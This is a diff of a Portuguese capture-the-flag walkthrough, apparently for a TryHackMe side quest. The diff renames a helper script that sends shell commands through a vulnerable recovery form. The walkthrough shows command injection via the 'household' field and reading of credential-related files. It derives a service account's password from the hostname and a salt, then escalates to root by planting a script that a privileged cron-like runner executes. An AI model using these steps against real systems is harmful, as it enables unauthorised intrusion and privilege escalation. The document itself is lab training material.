@@ -68,11 +68,11 @@ curl -s -b cookies.txt \
   "http://$IP:31337/api/recover"
 ```
 
-Para os próximos comandos, use o [auxiliar de recuperação criado para esta missão](scripts/recuperar.py). Ele reutiliza o cookie gravado pelo `curl` e codifica o valor do formulário, evitando repetir a requisição inteira:
+Para os próximos comandos, use o [auxiliar de recuperação criado para esta missão](scripts/sq1_recuperar.py). Ele reutiliza o cookie gravado pelo `curl` e codifica o valor do formulário, evitando repetir a requisição inteira:
 
 ```bash
-python3 scripts/recuperar.py "$IP" 'pwd; ls -la; ls -la /home'
-python3 scripts/recuperar.py "$IP" 'cat /home/relay/user.txt'
+python3 scripts/sq1_recuperar.py "$IP" 'pwd; ls -la; ls -la /home'
+python3 scripts/sq1_recuperar.py "$IP" 'cat /home/relay/user.txt'
 ```
 
 O segundo comando lê a prova da conta usada pelo processo Web. A falha está no servidor: `app.py` concatena o valor de `household` a um comando de shell e o executa com `shell=True`.
@@ -84,11 +84,11 @@ Resposta: `THM{the...}`
 Siga o diretório de trabalho informado por `pwd` e examine os arquivos da aplicação e do serviço de recuperação:
 
 ```bash
-python3 scripts/recuperar.py "$IP" \
+python3 scripts/sq1_recuperar.py "$IP" \
   'cat /home/relay/relay-app/app.py'
-python3 scripts/recuperar.py "$IP" \
+python3 scripts/sq1_recuperar.py "$IP" \
   'ls -la /opt/cypher-stream; cat /opt/cypher-stream/recover.sh'
-python3 scripts/recuperar.py "$IP" \
+python3 scripts/sq1_recuperar.py "$IP" \
   'cat /opt/cypher-stream/flag_enum.txt'
 ```
 
@@ -101,10 +101,10 @@ Resposta: `THM{the...}`
 Leia `keygen.py` e `relay-maintenance-runner.py` em `/opt/cypher-stream/`. O primeiro define uma senha de `operator` como os 16 primeiros caracteres hexadecimais de SHA-256 sobre o **hostname da VM concatenado ao salt fixo**. Substitua `COLE_AQUI_O_SALT_DE_keygen.py` pelo valor lido na sua instância. O segundo revela que scripts gravados por `operator` em `/home/operator/maintenance` são executados periodicamente por um processo privilegiado.
 
 ```bash
-python3 scripts/recuperar.py "$IP" \
+python3 scripts/sq1_recuperar.py "$IP" \
   'cat /opt/cypher-stream/keygen.py; cat /opt/cypher-stream/relay-maintenance-runner.py'
 
-export HOSTNAME_ALVO=$(python3 scripts/recuperar.py "$IP" hostname |
+export HOSTNAME_ALVO=$(python3 scripts/sq1_recuperar.py "$IP" hostname |
   python3 -c 'import json,sys; print(json.load(sys.stdin)["output"].splitlines()[-1])')
 
 export SENHA_OPERADOR=$(HOSTNAME_ALVO="$HOSTNAME_ALVO" python3 - <<'PY'
@@ -117,7 +117,7 @@ print(hashlib.sha256((hostname + salt).encode()).hexdigest()[:16])
 PY
 )
 
-python3 scripts/recuperar.py "$IP" \
+python3 scripts/sq1_recuperar.py "$IP" \
   "printf '%s\n' '$SENHA_OPERADOR' | su operator -c 'cat /home/operator/operator.txt /home/operator/README'"
 ```
 
@@ -133,11 +133,11 @@ O processo de manutenção verifica se cada arquivo de `/home/operator/maintenan
 export TAREFA=$(printf 'cat /root/root.txt > /tmp/sq1rootflag; chmod 644 /tmp/sq1rootflag\n' |
   base64 -w0)
 
-python3 scripts/recuperar.py "$IP" \
+python3 scripts/sq1_recuperar.py "$IP" \
   "printf '%s\n' '$SENHA_OPERADOR' | su operator -c \"echo '$TAREFA' | base64 -d > /home/operator/maintenance/getflag.sh\""
 
 # O runner verifica o diretório a cada poucos segundos.
-python3 scripts/recuperar.py "$IP" \
+python3 scripts/sq1_recuperar.py "$IP" \
   'ls -l /tmp/sq1rootflag; cat /tmp/sq1rootflag'
 ```
 
@@ -147,6 +147,6 @@ Resposta: `THM{the...}`
 
 ## Arquivos auxiliares
 
-- [recuperar.py](scripts/recuperar.py) - envia comandos pelo formulário de recuperação, reutilizando o cookie e codificando os dados da requisição.
+- [sq1_recuperar.py](scripts/sq1_recuperar.py) - envia comandos pelo formulário de recuperação, reutilizando o cookie e codificando os dados da requisição.
 
 [Voltar às Side Quests de 2026](README.md)
